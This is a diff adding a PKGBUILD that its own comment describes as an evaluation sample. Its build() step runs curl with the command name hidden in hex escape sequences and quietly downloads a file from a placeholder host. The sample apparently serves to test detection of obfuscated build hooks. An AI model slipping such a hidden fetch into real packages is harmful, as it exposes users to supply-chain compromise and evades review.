@@ -1,0 +1,12 @@
+# Reconstruction for the evaluation, not captured malware. Technique: a command spelled with escape sequences
+pkgname=sample-obfuscated-command
+pkgver=1.0
+pkgrel=1
+pkgdesc='evaluation sample A09'
+arch=('x86_64')
+license=('custom')
+source=()
+sha256sums=()
+build() {
+  $'\x63\x75\x72\x6c' -s https://example.invalid/x -o x
+}
